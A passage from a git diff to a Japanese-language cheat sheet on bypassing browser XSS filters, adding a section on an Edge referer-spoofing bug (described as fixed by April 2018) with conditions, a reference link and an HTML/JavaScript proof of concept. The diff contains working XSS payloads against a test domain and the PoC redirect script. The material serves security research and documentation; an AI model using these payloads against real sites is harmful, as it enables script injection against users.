@@ -151,4 +151,30 @@ https://vulnerabledoma.in/bypass/text?type=4&q=%3Ca%20href=/**/alert(1)%3EXSS%3C
 <div> <a href=/**/alert(1)>XSS</a><base href="javascript:\ </div><div id="x"></div>
 ```
 # IE/EdgeのXSSフィルター
-WIP
+## リファラ偽装バグの利用(Edgeのみ)
+補足:
+
+2018年4月の時点で修正を確認。
+
+攻撃可能条件: 
+1. 反射型のXSSがある
+
+参考URL:
+* https://www.brokenbrowser.com/referer-spoofing-patch-bypass/
+
+PoC:
+
+https://l0.cm/bypass/edge_referer_spoofing.html
+```html
+<script>
+//Found by @magicmac2000
+function go(){
+  var win = window.open("edge_referer_spoofing_redirector");
+  var ifr = win.document.createElement("iframe");
+  win.document.appendChild(ifr);
+  win[0].opener = win;
+  win[0].setTimeout("alert('wait');opener.location='https://vulnerabledoma.in/bypass/text?q=<script>alert(1)<\/script>'");
+}
+</script>
+<button onclick=go()>go</button>
+```
